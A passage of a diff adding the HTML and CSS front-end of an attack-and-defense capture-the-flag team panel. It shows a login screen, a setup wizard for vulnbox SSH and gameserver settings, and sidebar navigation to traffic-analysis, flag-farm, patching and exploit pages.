@@ -1,0 +1,2222 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8"/><meta name="viewport" content="width=device-width,initial-scale=1"/>
+<title>Albania CTF Panel v2</title>
+<link href="https://fonts.googleapis.com/css2?family=Space+Mono:wght@400;700&family=Bebas+Neue&family=DM+Sans:wght@300;400;500;700&display=swap" rel="stylesheet">
+<style>
+*,*::before,*::after{box-sizing:border-box;margin:0;padding:0}
+:root{
+  --bg:#050508;--surface:#0c0c14;--card:#0f0f1c;--border:#1a1a2e;--border2:#252540;
+  --red:#ff2d55;--red-dim:rgba(255,45,85,0.12);--red-glow:rgba(255,45,85,0.4);
+  --cyan:#00d4ff;--green:#00ff88;--yellow:#ffd200;
+  --text:#d8e0f0;--muted:#5a6280;
+  --mono:'Space Mono',monospace;--display:'Bebas Neue',sans-serif;--sans:'DM Sans',sans-serif;
+  --nav-w:240px;
+}
+html{scroll-behavior:smooth}
+body{background:var(--bg);color:var(--text);font-family:var(--sans);min-height:100vh;overflow-x:hidden}
+body::before{content:'';position:fixed;inset:0;
+  background-image:linear-gradient(rgba(255,45,85,0.025) 1px,transparent 1px),linear-gradient(90deg,rgba(255,45,85,0.025) 1px,transparent 1px);
+  background-size:40px 40px;pointer-events:none;z-index:0}
+
+/* ── MAIN LAYOUT ── */
+.layout{display:grid;grid-template-columns:var(--nav-w) 1fr;grid-template-rows:60px 1fr;min-height:100vh;position:relative;z-index:1;transition:grid-template-columns 0.25s ease}
+.layout.nav-collapsed{--nav-w:56px}
+
+@media(max-width:768px){
+  :root{--nav-w:0px}
+  .layout{grid-template-columns:1fr}
+  nav.sidebar{position:fixed;top:0;left:0;bottom:0;width:240px;transform:translateX(-100%);transition:transform .25s;z-index:90;padding-top:60px;background:rgba(8,8,16,.99)}
+  nav.sidebar.mobile-open{transform:translateX(0)}
+  main.content{padding:16px 12px}
+  .grid-4{grid-template-columns:1fr 1fr!important}
+  .grid-2{grid-template-columns:1fr!important}
+}
+
+/* ── HEADER ── */
+header{grid-column:1/-1;background:rgba(5,5,8,0.97);border-bottom:1px solid var(--border);display:flex;align-items:center;justify-content:space-between;padding:0 1.5rem;position:sticky;top:0;z-index:100;backdrop-filter:blur(20px);}
+.logo{display:flex;align-items:center;gap:10px}
+.logo-eagle{font-size:1.6rem;filter:drop-shadow(0 0 10px rgba(255,45,85,0.7))}
+.logo-text{font-family:var(--display);font-size:1.4rem;letter-spacing:3px;color:#fff}
+.logo-text span{color:var(--red)}
+.logo-sub{font-family:var(--mono);font-size:0.55rem;color:#fff;letter-spacing:2px;margin-top:1px}
+.header-right{display:flex;align-items:center;gap:1rem}
+.pill{display:flex;align-items:center;gap:6px;background:var(--surface);border:1px solid var(--border2);padding:5px 12px;border-radius:100px;font-family:var(--mono);font-size:0.65rem}
+.dot{width:7px;height:7px;border-radius:50%}
+.dot-on{background:var(--green);box-shadow:0 0 8px var(--green);animation:blink 2s infinite}
+.dot-off{background:var(--red)}
+.dot-warn{background:var(--yellow)}
+@keyframes blink{0%,100%{opacity:1}50%{opacity:0.3}}
+.tick{font-family:var(--mono);font-size:0.7rem;color:var(--yellow);background:rgba(255,210,0,0.08);border:1px solid rgba(255,210,0,0.2);padding:5px 12px;border-radius:4px}
+.user-badge{font-family:var(--mono);font-size:0.65rem;color:var(--cyan);cursor:pointer}
+.nav-toggle{width:32px;height:32px;background:transparent;border:1px solid var(--border2);border-radius:4px;cursor:pointer;display:flex;flex-direction:column;align-items:center;justify-content:center;gap:5px;padding:0;flex-shrink:0;transition:border-color 0.15s;}
+.nav-toggle:hover{border-color:var(--red)}
+.nav-toggle span{display:block;width:16px;height:2px;background:var(--text);border-radius:2px}
+
+/* ── SIDEBAR ── */
+nav{background:var(--surface);border-right:1px solid var(--border);padding:1rem 0;overflow-y:auto;overflow-x:hidden;transition:all 0.25s ease}
+.nav-group{margin-bottom:1.2rem}
+.nav-label{font-family:var(--mono);font-size:0.55rem;letter-spacing:4px;color:#fff;text-transform:uppercase;padding:0 1.2rem;margin-bottom:0.4rem;white-space:nowrap;overflow:hidden;transition:opacity 0.2s}
+.nav-item{display:flex;align-items:center;gap:10px;padding:9px 1.2rem;cursor:pointer;font-size:0.78rem;font-weight:500;color:var(--text);text-transform:uppercase;letter-spacing:1px;border-left:2px solid transparent;transition:all 0.15s;white-space:nowrap;overflow:hidden;position:relative;}
+.nav-item:hover{color:#fff;background:rgba(255,255,255,0.03)}
+.nav-item.active{color:var(--red);border-left-color:var(--red);background:var(--red-dim)}
+.nav-icon-svg{width:18px;height:18px;flex-shrink:0;opacity:0.7;transition:opacity 0.15s}
+.nav-item:hover .nav-icon-svg,.nav-item.active .nav-icon-svg{opacity:1}
+.nav-item.active .nav-icon-svg{filter:drop-shadow(0 0 4px var(--red))}
+.nav-txt{flex:1;transition:opacity 0.2s}
+.nav-badge{margin-left:auto;background:var(--red);color:#fff;font-family:var(--mono);font-size:0.58rem;padding:1px 6px;border-radius:100px;flex-shrink:0}
+.layout.nav-collapsed .nav-label{opacity:0;height:0;margin:0;overflow:hidden}
+.layout.nav-collapsed .nav-group{margin-bottom:0.3rem}
+.layout.nav-collapsed .nav-txt{opacity:0;width:0;overflow:hidden}
+.layout.nav-collapsed .nav-badge{display:none}
+.layout.nav-collapsed .nav-item{padding:11px;justify-content:center;border-left:2px solid transparent}
+.layout.nav-collapsed .nav-item.active{border-left-color:var(--red)}
+.layout.nav-collapsed .nav-item[title]:hover::after{content:attr(title);position:absolute;left:calc(56px + 4px);top:50%;transform:translateY(-50%);background:var(--card);border:1px solid var(--border2);padding:5px 10px;border-radius:4px;font-family:var(--mono);font-size:0.68rem;color:var(--text);white-space:nowrap;z-index:200;pointer-events:none}
+
+/* ── MAIN ── */
+main{padding:1.5rem;overflow-y:auto;background:var(--bg)}
+.page{display:none}.page.active{display:block}
+.page-title{font-family:var(--display);font-size:2rem;letter-spacing:4px;color:#fff;text-shadow:0 0 30px rgba(255,45,85,0.3)}
+.page-sub{font-family:var(--mono);font-size:0.62rem;color:#fff;letter-spacing:2px;margin-top:3px;margin-bottom:1.5rem}
+
+/* ── CARDS ── */
+.card{background:var(--card);border:1px solid var(--border);border-radius:8px;padding:1.4rem;margin-bottom:1.2rem;position:relative;overflow:hidden}
+.card::before{content:'';position:absolute;top:0;left:0;right:0;height:1px;background:linear-gradient(90deg,transparent,rgba(255,45,85,0.2),transparent)}
+.card-title{font-family:var(--mono);font-size:0.6rem;letter-spacing:3px;text-transform:uppercase;color:#fff;margin-bottom:1rem;display:flex;align-items:center;gap:8px}
+.card-title::after{content:'';flex:1;height:1px;background:var(--border)}
+.card-title-icon{color:var(--red)}
+
+/* ── GRIDS ── */
+.grid-2{display:grid;grid-template-columns:1fr 1fr;gap:1.2rem}
+.grid-4{display:grid;grid-template-columns:repeat(4,1fr);gap:1rem}
+
+/* ── STATS ── */
+.stat{background:var(--card);border:1px solid var(--border);border-radius:8px;padding:1.2rem;position:relative;overflow:hidden}
+.stat::after{content:'';position:absolute;bottom:0;left:0;right:0;height:2px;background:linear-gradient(90deg,transparent,var(--accent,var(--red)),transparent)}
+.stat-val{font-family:var(--display);font-size:2.6rem;letter-spacing:2px;color:var(--accent,var(--red));line-height:1}
+.stat-lbl{font-family:var(--mono);font-size:0.58rem;letter-spacing:3px;text-transform:uppercase;color:#fff;margin-top:5px}
+
+/* ── BUTTONS ── */
+.btn{display:inline-flex;align-items:center;gap:6px;padding:8px 16px;border:none;border-radius:4px;font-family:var(--mono);font-size:0.72rem;font-weight:700;letter-spacing:1px;text-transform:uppercase;cursor:pointer;transition:all 0.15s}
+.btn-red{background:var(--red);color:#fff}.btn-red:hover{background:#ff1a45;box-shadow:0 0 20px rgba(255,45,85,0.4)}
+.btn-green{background:var(--green);color:#000}.btn-green:hover{box-shadow:0 0 20px rgba(0,255,136,0.4)}
+.btn-cyan{background:var(--cyan);color:#000}.btn-cyan:hover{box-shadow:0 0 20px rgba(0,212,255,0.4)}
+.btn-yellow{background:var(--yellow);color:#000}.btn-yellow:hover{box-shadow:0 0 20px rgba(255,210,0,0.4)}
+.btn-ghost{background:transparent;color:var(--text);border:1px solid var(--border2)}.btn-ghost:hover{border-color:var(--red);color:var(--red)}
+.btn-danger{background:rgba(255,45,85,0.1);color:var(--red);border:1px solid rgba(255,45,85,0.3)}.btn-danger:hover{background:var(--red);color:#fff}
+.btn-sm{padding:5px 10px;font-size:0.65rem}
+.w-full{width:100%;justify-content:center}
+.flex{display:flex}.gap-1{gap:0.5rem}.gap-2{gap:1rem}.items-center{align-items:center}.justify-between{justify-content:space-between}.justify-center{justify-content:center}
+.mb-1{margin-bottom:0.5rem}.mb-2{margin-bottom:1rem}.mt-1{margin-top:0.5rem}.mt-2{margin-top:1rem}.text-center{text-align:center}
+
+/* ── INPUTS ── */
+.form-group{margin-bottom:0.9rem}
+.form-label{display:block;font-family:var(--mono);font-size:0.58rem;letter-spacing:2px;text-transform:uppercase;color:#fff;opacity:1;margin-bottom:5px}
+.form-input{width:100%;background:rgba(255,255,255,0.05);border:1px solid var(--border2);border-radius:4px;padding:8px 11px;color:var(--text);font-family:var(--mono);font-size:0.82rem;outline:none;transition:border-color 0.15s}
+.form-input:focus{border-color:var(--red)}
+.form-input::placeholder{color:var(--muted)}
+select.form-input option{background:#0f0f1c;color:var(--text)}
+textarea.form-input{resize:vertical;min-height:80px}
+
+/* ── TERMINAL ── */
+.terminal{background:#02020a;border:1px solid var(--border);border-radius:6px;padding:1rem;font-family:var(--mono);font-size:0.75rem;color:#7aff9e;max-height:300px;overflow-y:auto;white-space:pre-wrap;word-break:break-all;line-height:1.6}
+
+/* ── ALERTS ── */
+.alert{padding:9px 12px;border-radius:4px;font-family:var(--mono);font-size:0.75rem;margin-bottom:0.8rem}
+.alert-ok{background:rgba(0,255,136,0.08);border:1px solid rgba(0,255,136,0.3);color:var(--green)}
+.alert-err{background:rgba(255,45,85,0.08);border:1px solid rgba(255,45,85,0.3);color:var(--red)}
+.alert-warn{background:rgba(255,210,0,0.08);border:1px solid rgba(255,210,0,0.3);color:var(--yellow)}
+.alert-info{background:rgba(0,212,255,0.06);border:1px solid rgba(0,212,255,0.3);color:#00d4ff}
+
+/* ── BADGES ── */
+.badge{display:inline-block;padding:2px 8px;border-radius:3px;font-family:var(--mono);font-size:0.6rem;letter-spacing:1px}
+.badge-green{background:rgba(0,255,136,0.1);color:var(--green);border:1px solid rgba(0,255,136,0.3)}
+.badge-red{background:rgba(255,45,85,0.15);color:var(--red);border:1px solid rgba(255,45,85,0.3)}
+.badge-cyan{background:rgba(0,212,255,0.08);color:var(--cyan);border:1px solid rgba(0,212,255,0.3)}
+.badge-yellow{background:rgba(255,210,0,0.1);color:var(--yellow);border:1px solid rgba(255,210,0,0.3)}
+.badge-gray{background:rgba(255,255,255,0.05);color:var(--muted);border:1px solid var(--border2)}
+
+/* ── TABLES ── */
+.tbl-wrap{overflow-x:auto}
+table{width:100%;border-collapse:collapse;font-family:var(--mono);font-size:0.75rem}
+th{text-align:left;padding:8px 12px;border-bottom:1px solid var(--border2);color:var(--muted);font-size:0.6rem;letter-spacing:2px;text-transform:uppercase}
+td{padding:8px 12px;border-bottom:1px solid var(--border);color:var(--text);vertical-align:middle}
+tr:last-child td{border-bottom:none}
+tr:hover td{background:rgba(255,255,255,0.02)}
+
+/* ── IFRAME EMBED ── */
+.iframe-container{width:100%;border-radius:8px;overflow:hidden;border:1px solid var(--border);background:var(--card);position:relative}
+.iframe-container iframe{width:100%;border:none;display:block}
+.iframe-toolbar{display:flex;align-items:center;gap:0.7rem;padding:8px 12px;background:var(--surface);border-bottom:1px solid var(--border);font-family:var(--mono);font-size:0.65rem;color:var(--muted)}
+.iframe-dot{width:10px;height:10px;border-radius:50%}
+.iframe-url{flex:1;background:rgba(255,255,255,0.04);border:1px solid var(--border2);border-radius:4px;padding:4px 10px;color:var(--text)}
+
+/* ── TICKET SYSTEM ── */
+.ticket{background:var(--surface);border:1px solid var(--border2);border-radius:6px;padding:1rem;margin-bottom:0.7rem;position:relative;overflow:hidden}
+.ticket::before{content:'';position:absolute;left:0;top:0;bottom:0;width:3px}
+.ticket-info::before{background:var(--cyan)}
+.ticket-warn::before{background:var(--yellow)}
+.ticket-ok::before{background:var(--green)}
+.ticket-err::before{background:var(--red)}
+.ticket-header{display:flex;align-items:center;justify-content:space-between;margin-bottom:0.5rem}
+.ticket-id{font-family:var(--mono);font-size:0.6rem;color:#fff}
+.ticket-time{font-family:var(--mono);font-size:0.6rem;color:#fff}
+.ticket-title{font-family:var(--mono);font-size:0.78rem;color:#fff;margin-bottom:0.3rem;font-weight:700}
+.ticket-body{font-family:var(--mono);font-size:0.72rem;color:#fff;line-height:1.5}
+.ticket-footer{margin-top:0.7rem;display:flex;gap:0.5rem;align-items:center;flex-wrap:wrap}
+
+/* ── PATCH-AI SPECIFIC ── */
+.service-row{display:flex;align-items:center;justify-content:space-between;padding:10px 0;border-bottom:1px solid var(--border)}
+.service-row:last-child{border-bottom:none}
+.service-name{font-family:var(--mono);font-size:0.78rem;color:var(--text)}
+.service-ver{font-family:var(--mono);font-size:0.68rem;color:#fff}
+.service-actions{display:flex;gap:0.5rem;align-items:center}
+.patch-btn{display:inline-flex;align-items:center;gap:5px;padding:5px 14px;border:none;border-radius:4px;font-family:var(--mono);font-size:0.7rem;font-weight:700;letter-spacing:1px;text-transform:uppercase;cursor:pointer;transition:all 0.15s;background:var(--yellow);color:#000}
+.patch-btn:hover{box-shadow:0 0 15px rgba(255,210,0,0.4)}
+.patch-btn.patched{background:var(--green);color:#000}
+.patch-ok-badge{display:inline-flex;align-items:center;gap:4px;font-family:var(--mono);font-size:0.65rem;color:var(--green);background:rgba(0,255,136,0.08);border:1px solid rgba(0,255,136,0.3);padding:4px 10px;border-radius:4px}
+
+/* ── BACKUP TAB ── */
+.backup-big-btn{display:flex;flex-direction:column;align-items:center;justify-content:center;gap:1rem;padding:3rem;background:var(--card);border:2px dashed var(--border2);border-radius:12px;cursor:pointer;transition:all 0.2s;width:100%;border:none}
+.backup-big-btn:hover .backup-big-btn-icon-wrap{box-shadow:0 0 40px rgba(0,212,255,0.3)}
+.backup-big-btn-icon-wrap{width:80px;height:80px;border-radius:50%;background:rgba(0,212,255,0.08);border:2px solid rgba(0,212,255,0.3);display:flex;align-items:center;justify-content:center;transition:all 0.2s}
+.backup-big-btn-label{font-family:var(--display);font-size:1.8rem;letter-spacing:4px;color:var(--cyan)}
+.backup-big-btn-sub{font-family:var(--mono);font-size:0.62rem;color:#fff;letter-spacing:2px}
+
+/* ── DISCOVERY TAB ── */
+.cmd-preset{background:var(--surface);border:1px solid var(--border2);border-radius:6px;padding:0.8rem 1rem;cursor:pointer;transition:all 0.15s;display:flex;align-items:flex-start;gap:10px}
+.cmd-preset:hover{border-color:var(--red);background:var(--red-dim)}
+.cmd-preset-name{font-family:var(--mono);font-size:0.72rem;color:var(--text);font-weight:700;margin-bottom:2px}
+.cmd-preset-cmd{font-family:var(--mono);font-size:0.62rem;color:var(--cyan)}
+.cmd-grid{display:grid;grid-template-columns:1fr 1fr;gap:0.7rem;margin-bottom:1rem}
+
+/* ── USER ROLES ── */
+.role-soc{color:var(--cyan);border-color:rgba(0,212,255,0.3);background:rgba(0,212,255,0.08)}
+.role-red{color:var(--red);border-color:rgba(255,45,85,0.3);background:rgba(255,45,85,0.08)}
+.role-patching{color:var(--yellow);border-color:rgba(255,210,0,0.3);background:rgba(255,210,0,0.08)}
+.role-sysadmin{color:var(--green);border-color:rgba(0,255,136,0.3);background:rgba(0,255,136,0.08)}
+.user-card{background:var(--surface);border:1px solid var(--border2);border-radius:6px;padding:1rem;display:flex;align-items:center;justify-content:space-between;margin-bottom:0.6rem}
+.user-info{display:flex;align-items:center;gap:12px}
+.user-avatar{width:36px;height:36px;border-radius:50%;background:var(--border2);display:flex;align-items:center;justify-content:center;font-family:var(--display);font-size:1rem;color:#fff}
+.user-name{font-family:var(--mono);font-size:0.8rem;color:var(--text);font-weight:700}
+.user-role-lbl{font-family:var(--mono);font-size:0.6rem;color:#fff;margin-top:2px}
+
+/* ── AUDIT LOG ── */
+.audit-row{display:flex;align-items:flex-start;gap:12px;padding:8px 0;border-bottom:1px solid var(--border);font-family:var(--mono);font-size:0.72rem}
+.audit-row:last-child{border-bottom:none}
+.audit-time{color:#fff;white-space:nowrap;font-size:0.62rem;min-width:130px}
+.audit-user{color:var(--cyan);min-width:90px}
+.audit-action{color:#fff;flex:1}
+.audit-tag{padding:1px 6px;border-radius:3px;font-size:0.58rem;white-space:nowrap}
+
+/* ── SECTION DIVIDER ── */
+.sect-divider{display:flex;align-items:center;gap:10px;margin:1.2rem 0;font-family:var(--mono);font-size:0.58rem;letter-spacing:3px;color:#fff;text-transform:uppercase}
+.sect-divider::before,.sect-divider::after{content:'';flex:1;height:1px;background:var(--border)}
+
+/* ── EXPLOIT-AI ── */
+.exploit-card{background:var(--surface);border:1px solid var(--border2);border-radius:6px;padding:1rem;margin-bottom:0.7rem}
+.exploit-card-head{display:flex;align-items:center;justify-content:space-between;margin-bottom:0.6rem}
+.exploit-card-name{font-family:var(--mono);font-size:0.8rem;font-weight:700;color:var(--text)}
+.exploit-card-ver{font-family:var(--mono);font-size:0.65rem;color:#fff}
+.exploit-snippet{font-family:var(--mono);font-size:0.68rem;color:#7aff9e;background:#02020a;border:1px solid var(--border);border-radius:4px;padding:0.7rem;max-height:120px;overflow-y:auto;white-space:pre;margin-bottom:0.6rem}
+.exploit-actions{display:flex;gap:0.5rem;align-items:center}
+
+/* ── EXPLOIT SUB-NAV (MDE style) ── */
+.exploit-subnav-item{display:flex;align-items:center;padding:10px 20px;font-family:var(--mono);font-size:0.7rem;letter-spacing:2px;text-transform:uppercase;color:#fff;cursor:pointer;border-bottom:2px solid transparent;transition:all 0.15s;user-select:none}
+.exploit-subnav-item:hover{color:#fff;background:rgba(255,255,255,0.03)}
+.exploit-subnav-item.active{color:var(--red);border-bottom-color:var(--red)}
+
+/* ── FLAGOUT TICKET ── */
+.flagout-ticket{background:var(--surface);border:1px solid var(--border2);border-left:3px solid var(--red);border-radius:6px;padding:1rem;margin-bottom:0.8rem}
+.flagout-ticket.generating{border-left-color:var(--yellow);animation:pulse-border 1s infinite}
+.flagout-ticket.ready{border-left-color:var(--green)}
+@keyframes pulse-border{0%,100%{opacity:1}50%{opacity:0.5}}
+.text-mono{font-family:var(--mono)}.text-xs{font-size:0.72rem}.text-sm{font-size:0.82rem}.text-muted{color:var(--muted)}
+.iframe-loading{display:flex;flex-direction:column;align-items:center;justify-content:center;height:500px;gap:1rem;font-family:var(--mono);font-size:0.72rem;color:var(--muted)}
+.spinner{width:32px;height:32px;border:2px solid var(--border2);border-top-color:var(--red);border-radius:50%;animation:spin 0.8s linear infinite}
+@keyframes spin{to{transform:rotate(360deg)}}
+</style>
+</head>
+<body>
+
+<!-- ═══════════════════════════════ LOGIN PAGE ══ -->
+<div id="loginPage" style="position:fixed;inset:0;z-index:1000;display:flex;align-items:center;justify-content:center;background:var(--bg)">
+  <div style="background:var(--card);border:1px solid var(--border2);border-radius:12px;padding:3rem;width:420px;position:relative;z-index:1">
+    <div style="position:absolute;top:0;left:0;right:0;height:2px;background:linear-gradient(90deg,transparent,var(--red),transparent);border-radius:12px 12px 0 0"></div>
+    <div style="text-align:center;font-size:3rem;margin-bottom:1rem;filter:drop-shadow(0 0 20px rgba(255,45,85,0.8))">🦅</div>
+    <div style="text-align:center;font-family:var(--display);font-size:2rem;letter-spacing:4px;color:#fff;margin-bottom:0.3rem">Albania CTF</div>
+    <div style="text-align:center;font-family:var(--mono);font-size:0.62rem;color:#fff;letter-spacing:3px;margin-bottom:2rem">EDISON PLAKU · ATTACK&amp;DEFENSE</div>
+    <div id="loginAlert" style="display:none;padding:10px;border-radius:4px;font-family:var(--mono);font-size:0.75rem;margin-bottom:1rem;background:rgba(255,45,85,0.1);border:1px solid rgba(255,45,85,0.3);color:var(--red)"></div>
+    <div class="form-group"><label class="form-label">Username</label><input class="form-input" id="loginUser" placeholder="admin" onkeydown="if(event.key==='Enter')doLogin()"/></div>
+    <div class="form-group"><label class="form-label">Password</label><input class="form-input" type="password" id="loginPass" placeholder="••••••••" onkeydown="if(event.key==='Enter')doLogin()"/></div>
+    <button class="btn btn-red w-full mt-2" id="loginBtn" onclick="doLogin()">→ Login</button>
+    <div style="margin-top:1.2rem;text-align:center">
+      <button class="btn btn-ghost btn-sm" onclick="enterDemoMode()" style="font-size:0.6rem;opacity:0.6">Continue Demo (no backend)</button>
+    </div>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════ CHANGE PASSWORD PAGE ══ -->
+<div id="changePassPage" style="display:none;position:fixed;inset:0;z-index:999;align-items:center;justify-content:center;background:rgba(5,5,8,0.97);backdrop-filter:blur(10px)">
+  <div style="background:var(--card);border:1px solid var(--yellow);border-radius:12px;padding:2.5rem;width:420px">
+    <div style="font-family:var(--display);font-size:1.6rem;letter-spacing:3px;color:#fff;margin-bottom:0.3rem">CHANGE PASSWORD</div>
+    <div style="font-family:var(--mono);font-size:0.75rem;color:var(--yellow);margin-bottom:1.5rem;background:rgba(255,210,0,0.08);border:1px solid rgba(255,210,0,0.3);padding:10px;border-radius:4px">⚠ This is your first login. You must set a new password before continuing.</div>
+    <div id="cpAlert" style="display:none;padding:10px;border-radius:4px;font-family:var(--mono);font-size:0.75rem;margin-bottom:1rem;background:rgba(255,45,85,0.1);border:1px solid rgba(255,45,85,0.3);color:var(--red)"></div>
+    <div class="form-group"><label class="form-label">Current Password</label><input class="form-input" type="password" id="cpOld" placeholder="••••••••"/></div>
+    <div class="form-group"><label class="form-label">New Password</label><input class="form-input" type="password" id="cpNew" placeholder="min 8 chars"/></div>
+    <div class="form-group"><label class="form-label">Confirm New Password</label><input class="form-input" type="password" id="cpConfirm" placeholder="repeat new password"/></div>
+    <button class="btn btn-yellow w-full mt-2" onclick="doChangePassword()">Set New Password →</button>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════ WIZARD PAGE ══ -->
+<div id="wizardPage" style="display:none;position:fixed;inset:0;z-index:998;align-items:center;justify-content:center;background:var(--bg)">
+  <div style="background:var(--card);border:1px solid var(--border2);border-radius:12px;padding:2.5rem;width:700px;max-height:90vh;overflow-y:auto">
+    <!-- Progress bar -->
+    <div style="display:flex;gap:0.5rem;margin-bottom:2rem" id="wizSteps">
+      <div class="wz-step active" id="ws0"></div>
+      <div class="wz-step" id="ws1"></div>
+      <div class="wz-step" id="ws2"></div>
+      <div class="wz-step" id="ws3"></div>
+    </div>
+
+    <!-- Step 0: Vulnbox -->
+    <div id="wz-0">
+      <div style="font-family:var(--display);font-size:1.8rem;letter-spacing:3px;color:#fff;margin-bottom:0.3rem">VULNBOX SETUP</div>
+      <div style="font-family:var(--mono);font-size:0.65rem;color:#fff;letter-spacing:2px;margin-bottom:1.5rem">STEP 1 OF 4 · SSH ACCESS</div>
+      <div class="form-group"><label class="form-label">Vulnbox IP</label><input class="form-input" id="wzVip" placeholder="10.60.85.1"/></div>
+      <div class="form-group"><label class="form-label">SSH User</label><input class="form-input" id="wzVuser" value="root" placeholder="root"/></div>
+      <div class="form-group"><label class="form-label">SSH Password</label><input class="form-input" type="password" id="wzVpass" placeholder="vulnbox password"/></div>
+      <div class="flex gap-1 mt-2">
+        <button class="btn btn-red" onclick="wzNext(0)">Next →</button>
+        <button class="btn btn-ghost btn-sm" onclick="enterDemoMode()">Skip (Demo)</button>
+      </div>
+    </div>
+
+    <!-- Step 1: Gameserver -->
+    <div id="wz-1" style="display:none">
+      <div style="font-family:var(--display);font-size:1.8rem;letter-spacing:3px;color:#fff;margin-bottom:0.3rem">GAMESERVER</div>
+      <div style="font-family:var(--mono);font-size:0.65rem;color:#fff;letter-spacing:2px;margin-bottom:1.5rem">STEP 2 OF 4 · COMPETITION CONFIG</div>
+      <div class="form-group"><label class="form-label">Gameserver IP</label><input class="form-input" id="wzGs" placeholder="10.10.0.1"/></div>
+      <div class="form-group"><label class="form-label">Team Token</label><input class="form-input" id="wzToken" placeholder="7d3eee1c-..."/></div>
+      <div class="form-group"><label class="form-label">Team ID</label><input class="form-input" id="wzTid" value="85" type="number"/></div>
+      <div class="form-group"><label class="form-label">Tulip URL</label><input class="form-input" id="wzTulip" value="http://localhost:3000"/></div>
+      <div class="form-group"><label class="form-label">LDF Farm URL</label><input class="form-input" id="wzFarm" value="http://localhost:5137"/></div>
+      <div class="flex gap-1 mt-2">
+        <button class="btn btn-ghost" onclick="wzBack(1)">← Back</button>
+        <button class="btn btn-red" onclick="wzNext(1)">Next →</button>
+      </div>
+    </div>
+
+    <!-- Step 2: Verify -->
+    <div id="wz-2" style="display:none">
+      <div style="font-family:var(--display);font-size:1.8rem;letter-spacing:3px;color:#fff;margin-bottom:0.3rem">VERIFY</div>
+      <div style="font-family:var(--mono);font-size:0.65rem;color:#fff;letter-spacing:2px;margin-bottom:1.5rem">STEP 3 OF 4 · TEST CONNECTIONS</div>
+      <div id="wzVerifyResults" style="margin-bottom:1.5rem">
+        <div class="text-mono text-xs" style="color:#fff">Press "Test Connections" to verify setup...</div>
+      </div>
+      <div class="flex gap-1 mt-2">
+        <button class="btn btn-ghost" onclick="wzBack(2)">← Back</button>
+        <button class="btn btn-cyan" onclick="wzVerify()">Test Connections</button>
+        <button class="btn btn-red" id="wzNextBtn2" style="display:none" onclick="wzNext(2)">Next →</button>
+      </div>
+    </div>
+
+    <!-- Step 3: Done -->
+    <div id="wz-3" style="display:none">
+      <div style="font-family:var(--display);font-size:1.8rem;letter-spacing:3px;color:#fff;margin-bottom:0.3rem">READY</div>
+      <div style="font-family:var(--mono);font-size:0.65rem;color:#fff;letter-spacing:2px;margin-bottom:1.5rem">ALBANIA CTF PANEL IS CONFIGURED</div>
+      <div class="alert alert-ok mb-2">✓ All systems configured. Good luck! 🦅🇦🇱</div>
+      <button class="btn btn-red" onclick="wzComplete()">→ Enter Panel</button>
+    </div>
+  </div>
+</div>
+
+
+<div class="layout" id="layout">
+
+<!-- HEADER -->
+<header>
+  <div class="logo" style="gap:14px">
+    <button class="nav-toggle" onclick="toggleNav()">
+      <span></span><span></span><span></span>
+    </button>
+    <span class="logo-eagle">🦅</span>
+    <div>
+      <div class="logo-text">Albania <span>CTF</span></div>
+      <div class="logo-sub">EDISON PLAKU · ATTACK&amp;DEFENSE</div>
+    </div>
+  </div>
+  <div class="header-right">
+    <div class="tick" id="tickDisplay">TICK — · —s</div>
+    <div class="pill"><span class="dot dot-on" id="hVPN"></span><span id="hVPNLbl">VPN ON</span></div>
+    <div class="pill"><span class="dot dot-on" id="hTulip"></span><span id="hTulipLbl">TULIP</span></div>
+    <div class="pill"><span class="dot dot-on" id="hFarm"></span><span id="hFarmLbl">LDF FARM</span></div>
+    <div class="user-badge" id="userBadge" onclick="if(confirm('Logout?')) doLogout()" title="Click to logout">SYS-ADMIN ▾</div>
+  </div>
+</header>
+
+<!-- SIDEBAR -->
+<nav id="sideNav">
+  <div class="nav-group">
+    <div class="nav-label">Overview</div>
+    <div class="nav-item active" data-page="dashboard" title="Dashboard" onclick="nav(this)">
+      <svg class="nav-icon-svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5"><rect x="3" y="3" width="7" height="7" rx="1"/><rect x="14" y="3" width="7" height="7" rx="1"/><rect x="3" y="14" width="7" height="7" rx="1"/><rect x="14" y="14" width="7" height="7" rx="1"/></svg>
+      <span class="nav-txt">Dashboard</span>
+    </div>
+  </div>
+  <div class="nav-group">
+    <div class="nav-label">Tools</div>
+    <div class="nav-item" data-page="tulip" title="Tulip" onclick="nav(this)">
+      <svg class="nav-icon-svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5"><path d="M12 22V13"/><path d="M12 13C12 13 7 11 7 6a5 5 0 0 1 10 0c0 5-5 7-5 7z"/><path d="M12 13C12 13 8 9 4 10"/><path d="M12 13C12 13 16 9 20 10"/></svg>
+      <span class="nav-txt">Tulip</span>
+    </div>
+    <div class="nav-item" data-page="ldf" title="LDF Farm" onclick="nav(this)">
+      <svg class="nav-icon-svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5"><circle cx="12" cy="12" r="10"/><polyline points="12 6 12 12 16 14"/></svg>
+      <span class="nav-txt">LDF Farm</span>
+    </div>
+  </div>
+  <div class="nav-group">
+    <div class="nav-label">AI Operations</div>
+    <div class="nav-item" data-page="patch-ai" title="Patch-AI" onclick="nav(this)">
+      <svg class="nav-icon-svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg>
+      <span class="nav-txt">Patch-AI</span>
+      <span class="nav-badge" id="patchBadge" style="display:none">0</span>
+    </div>
+    <div class="nav-item" data-page="exploit-ai" title="Exploit-AI" onclick="nav(this)">
+      <svg class="nav-icon-svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5"><polygon points="13 2 3 14 12 14 11 22 21 10 12 10 13 2"/></svg>
+      <span class="nav-txt">Exploit-AI</span>
+    </div>
+  </div>
+  <div class="nav-group">
+    <div class="nav-label">Operations</div>
+    <div class="nav-item" data-page="backup" title="Backup" onclick="nav(this)">
+      <svg class="nav-icon-svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5"><path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4"/><polyline points="7 10 12 15 17 10"/><line x1="12" y1="15" x2="12" y2="3"/></svg>
+      <span class="nav-txt">Backup</span>
+    </div>
